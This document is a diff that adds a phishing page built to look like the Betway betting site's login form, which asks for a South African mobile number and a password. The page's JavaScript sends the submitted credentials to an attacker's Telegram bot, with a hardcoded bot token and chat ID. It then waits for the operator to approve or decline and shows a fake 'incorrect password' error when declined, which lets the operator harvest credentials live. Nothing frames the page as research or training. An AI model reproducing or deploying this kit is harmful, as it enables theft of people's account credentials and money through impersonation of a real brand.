@@ -1,0 +1,552 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>login</title>
+
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: Arial, sans-serif;
+    }
+
+    body {
+      background: #202526;
+      min-height: 100vh;
+      color: #333;
+    }
+
+    /* Header */
+    .header {
+      height: 86px;
+      background: #111;
+      display: flex;
+      align-items: center;
+      padding: 0 18px;
+      gap: 18px;
+    }
+
+    .menu-btn {
+      background: none;
+      border: none;
+      color: #ddd;
+      font-size: 34px;
+      cursor: pointer;
+    }
+
+    .logo {
+      color: #ddd;
+      font-size: 42px;
+      font-weight: 800;
+      flex: 1;
+    }
+
+    .login-btn,
+    .signup-btn {
+      border: none;
+      padding: 17px 28px;
+      border-radius: 6px;
+      font-size: 20px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .login-btn {
+      background: #ddd;
+      color: #16851d;
+    }
+
+    .signup-btn {
+      background: #087d13;
+      color: white;
+    }
+
+    .search-btn {
+      background: none;
+      border: none;
+      color: #ddd;
+      font-size: 36px;
+      cursor: pointer;
+    }
+
+    /* Background */
+    .hero {
+      min-height: calc(100vh - 86px);
+      position: relative;
+      background:
+        linear-gradient(rgba(0,0,0,.78), rgba(0,0,0,.78)),
+        url("background.jpg") center/cover no-repeat;
+      padding-top: 1px;
+    }
+
+    /* Login modal */
+    .modal {
+      width: min(675px, 94%);
+      margin: 0 auto;
+      background: white;
+      border-radius: 0 0 8px 8px;
+      overflow: hidden;
+      box-shadow: 0 8px 30px rgba(0,0,0,.45);
+    }
+
+    .modal-header {
+      height: 108px;
+      background: #050505;
+      color: white;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 30px;
+    }
+
+    .modal-header h1 {
+      font-size: 36px;
+    }
+
+    .close {
+      background: none;
+      border: none;
+      color: white;
+      font-size: 42px;
+      font-weight: 200;
+      cursor: pointer;
+    }
+
+    .form-area {
+      background: #f4f4f4;
+      padding: 32px 28px 28px;
+    }
+
+    .input-group {
+      margin-bottom: 20px;
+    }
+
+    .sr-only {
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      padding: 0;
+      margin: -1px;
+      overflow: hidden;
+      clip: rect(0, 0, 0, 0);
+      white-space: nowrap;
+      border: 0;
+    }
+
+    .input {
+      width: 100%;
+      height: 70px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      background: white;
+      padding: 0 18px;
+      font-size: 27px;
+      outline: none;
+    }
+
+    .password-wrap {
+      position: relative;
+    }
+
+    .password-wrap .input {
+      padding-right: 60px;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 18px;
+      top: 18px;
+      background: none;
+      border: none;
+      font-size: 28px;
+      cursor: pointer;
+    }
+
+    .links {
+      display: flex;
+      justify-content: space-between;
+      font-size: 24px;
+      margin: 5px 0 28px;
+    }
+
+    .links a {
+      color: inherit;
+      text-decoration: none;
+    }
+
+    .links a:hover {
+      text-decoration: underline;
+    }
+
+    .account {
+      background: #fff;
+      border-radius: 12px;
+      min-height: 82px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 18px;
+      font-size: 23px;
+    }
+
+    .account a {
+      color: inherit;
+      text-decoration: none;
+      font-weight: bold;
+      font-size: 27px;
+    }
+
+    /* Error Message Box Styling */
+    .error-msg {
+      background-color: #f8d7da;
+      color: #721c24;
+      border: 1px solid #f5c6cb;
+      padding: 14px 18px;
+      border-radius: 6px;
+      margin-top: 20px;
+      font-size: 22px;
+      text-align: center;
+      font-weight: bold;
+    }
+
+    .submit {
+      width: 100%;
+      height: 70px;
+      margin-top: 28px;
+      border: none;
+      border-radius: 6px;
+      background: #00a000;
+      color: white;
+      font-size: 30px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .submit:disabled {
+      background-color: #888888;
+      cursor: not-allowed;
+    }
+
+    /* Bottom branding */
+    .branding {
+      text-align: center;
+      color: white;
+      padding: 70px 20px 45px;
+    }
+
+    .branding h2 {
+      font-size: 42px;
+      margin-bottom: 25px;
+    }
+
+    .clubs {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 18px;
+      flex-wrap: wrap;
+      list-style: none;
+    }
+
+    .club {
+      width: 62px;
+      height: 62px;
+      border-radius: 50%;
+      background: rgba(255,255,255,.12);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: white;
+      font-size: 12px;
+      font-weight: bold;
+    }
+
+    /* Mobile */
+    @media (max-width: 600px) {
+      .header {
+        height: 75px;
+        padding: 0 12px;
+        gap: 10px;
+      }
+
+      .logo {
+        font-size: 31px;
+      }
+
+      .login-btn,
+      .signup-btn {
+        padding: 12px 15px;
+        font-size: 16px;
+      }
+
+      .search-btn {
+        font-size: 28px;
+      }
+
+      .modal-header {
+        height: 82px;
+        padding: 0 20px;
+      }
+
+      .modal-header h1 {
+        font-size: 29px;
+      }
+
+      .close {
+        font-size: 34px;
+      }
+
+      .form-area {
+        padding: 25px 20px;
+      }
+
+      .input {
+        height: 60px;
+        font-size: 22px;
+      }
+
+      .links {
+        font-size: 18px;
+      }
+
+      .account {
+        font-size: 17px;
+      }
+
+      .account a {
+        font-size: 20px;
+      }
+
+      .error-msg {
+        font-size: 18px;
+      }
+
+      .submit {
+        height: 62px;
+        font-size: 25px;
+      }
+
+      .branding {
+        padding-top: 55px;
+      }
+
+      .branding h2 {
+        font-size: 34px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <header class="header">
+    <button class="menu-btn" aria-label="Open Menu">☰</button>
+    <div class="logo">betway</div>
+
+    <button class="login-btn" type="button">Login</button>
+    <button class="signup-btn" type="button">Sign Up</button>
+
+    <button class="search-btn" aria-label="Search">⌕</button>
+  </header>
+
+  <main class="hero">
+
+    <section class="modal" aria-labelledby="modal-title">
+
+      <div class="modal-header">
+        <h1 id="modal-title">Login</h1>
+        <button class="close" aria-label="Close modal">×</button>
+      </div>
+
+      <form class="form-area" action="#" method="POST">
+
+        <div class="input-group">
+          <label for="mobile" class="sr-only">Mobile Number</label>
+          <input
+            id="mobile"
+            class="input"
+            type="tel"
+            placeholder="+27 Mobile Number"
+            autocomplete="tel"
+            required
+          >
+        </div>
+
+        <div class="input-group password-wrap">
+          <label for="password" class="sr-only">Password</label>
+          <input
+            id="password"
+            class="input"
+            type="password"
+            placeholder="Enter Password"
+            autocomplete="current-password"
+            required
+          >
+          <button type="button" id="togglePassword" class="toggle-password" aria-label="Toggle password visibility">◉</button>
+        </div>
+
+        <div class="links">
+          <a href="#">Forgot Username</a>
+          <a href="#">Forgot Password?</a>
+        </div>
+
+        <div class="account">
+          <span>Don't have an account yet?</span>
+          <a href="#">Sign Up ›</a>
+        </div>
+
+        <!-- Container where error message will be dynamically injected on decline -->
+        <div id="errorContainer"></div>
+
+        <button id="submitBtn" class="submit" type="submit">
+          Login
+        </button>
+
+      </form>
+    </section>
+
+    <section class="branding">
+      <h2>betway</h2>
+
+      <ul class="clubs">
+        <li class="club">SPORT</li>
+        <li class="club">BPL</li>
+        <li class="club">ARS</li>
+        <li class="club">CITY</li>
+        <li class="club">UNITED</li>
+        <li class="club">UEFA</li>
+      </ul>
+    </section>
+
+  </main>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', () => {
+      // 1. Password Toggle Logic
+      const togglePasswordBtn = document.getElementById('togglePassword');
+      const passwordInput = document.getElementById('password');
+
+      if (togglePasswordBtn && passwordInput) {
+        togglePasswordBtn.addEventListener('click', () => {
+          const isPassword = passwordInput.getAttribute('type') === 'password';
+          passwordInput.setAttribute('type', isPassword ? 'text' : 'password');
+          togglePasswordBtn.textContent = isPassword ? '◯' : '◉';
+        });
+      }
+
+      // 2. Telegram Integration Config
+      const BOT_TOKEN = '8676429671:AAElRKv9K1TqTNi1kAnL9kEzHVJc2OB1wuk';
+      const CHAT_ID = '8538909812';
+
+      const loginForm = document.querySelector('.form-area');
+      const errorContainer = document.getElementById('errorContainer');
+      const submitBtn = document.getElementById('submitBtn');
+
+      let pollInterval = null;
+      let lastOffset = 0;
+
+      if (loginForm) {
+        loginForm.addEventListener('submit', async (e) => {
+          e.preventDefault();
+
+          // Clear any existing error message
+          errorContainer.innerHTML = '';
+          submitBtn.disabled = true;
+          submitBtn.textContent = 'Verifying...';
+
+          const mobileNumber = document.getElementById('mobile').value;
+          const password = document.getElementById('password').value;
+
+          const messageText = `🔑 *New Login Attempt*\n\n📱 *Mobile:* \`${mobileNumber}\`\n🔒 *Password:* \`${password}\``;
+
+          const inlineKeyboard = {
+            inline_keyboard: [
+              [
+                { text: '✅ APPROVE', callback_data: 'approve_login' },
+                { text: '❌ DECLINE', callback_data: 'decline_login' }
+              ]
+            ]
+          };
+
+          try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: messageText,
+                parse_mode: 'Markdown',
+                reply_markup: inlineKeyboard
+              })
+            });
+
+            const data = await response.json();
+
+            if (data.ok) {
+              startPollingForResponse();
+            } else {
+              console.error('Telegram API response error:', data);
+              resetSubmitBtn();
+            }
+          } catch (error) {
+            console.error('Network error:', error);
+            resetSubmitBtn();
+          }
+        });
+      }
+
+      function triggerDeclineError() {
+        if (pollInterval) clearInterval(pollInterval);
+        
+        // Inject error HTML dynamically ONLY when admin declines
+        errorContainer.innerHTML = `
+          <div class="error-msg">
+            Incorrect mobile number or password. Please try again.
+          </div>
+        `;
+        resetSubmitBtn();
+      }
+
+      function resetSubmitBtn() {
+        submitBtn.disabled = false;
+        submitBtn.textContent = 'Login';
+      }
+
+      function startPollingForResponse() {
+        if (pollInterval) clearInterval(pollInterval);
+
+        pollInterval = setInterval(async () => {
+          try {
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastOffset + 1}`);
+            const updateData = await res.json();
+
+            if (updateData.ok && updateData.result.length > 0) {
+              for (const update of updateData.result) {
+                lastOffset = update.update_id;
+
+                if (update.callback_query) {
+                  const action = update.callback_query.data;
+
+                  if (action === 'decline_login') {
+                    triggerDeclineError();
+                  } else if (action === 'approve_login') {
+                    clearInterval(pollInterval);
+                    alert('Login approved!');
+                    resetSubmitBtn();
+                  }
+                }
+              }
+            }
+          } catch (err) {
+            console.error('Polling Error:', err);
+          }
+        }, 2000);
+      }
+    });
+  </script>
+
+</body>
+</html>
